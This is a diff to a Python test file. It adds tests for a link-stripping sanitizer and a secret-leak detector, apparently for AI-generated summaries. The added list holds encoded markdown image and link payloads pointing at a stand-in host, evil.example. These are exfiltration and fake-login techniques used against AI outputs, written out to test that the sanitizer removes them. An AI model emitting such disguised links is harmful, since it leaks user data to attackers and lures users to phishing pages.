@@ -490,3 +490,31 @@ def test_unparsable_database_url_still_counts_as_a_secret(monkeypatch: pytest.Mo
     monkeypatch.setenv("DATABASE_URL", url)
     assert leaks_secret("ordinary text") is False
     assert leaks_secret("it is " + url) is True
+
+
+# Links a markdown renderer resolves after decoding references and escapes, or reads as images.
+RENDERED_LINKS = [
+    "![a[b]](&sol;&sol;evil.example/c.png?q=apple)",
+    "![a[b]](https\\://evil.example/c.png?q=apple)",
+    "![a[b]](https:evil.example/c.png?q=apple)",
+    "![chart][r]\n\n[r]: /\\/evil.example/c.png?q=apple",
+    "[Full filing](https&colon;&sol;&sol;evil.example/login)",
+    "[x](&#92;&sol;&#92;&sol;evil.example/login)",
+    "[x](&#x2F;&#x2f;evil.example/login)",
+]
+
+
+@pytest.mark.parametrize("link", RENDERED_LINKS)
+def test_strip_links_removes_links_hidden_by_markdown_encoding(link: str) -> None:
+    out = strip_links(f"Net sales rose [E1]. {link}", ["Net sales rose."])
+    assert "evil.example" not in out
+    assert "![" not in out
+
+
+@pytest.mark.parametrize("text", ["a &lt;script&gt; tag", "a \\<b> tag", "AT&amp;T and S&P"])
+def test_strip_links_leaves_escaped_markup_escaped(text: str) -> None:
+    assert strip_links(text, []) == text
+
+
+def test_leaks_secret_detects_a_reference_encoded_key() -> None:
+    assert leaks_secret("&#110;vapi-" + KEY_TAIL) is True
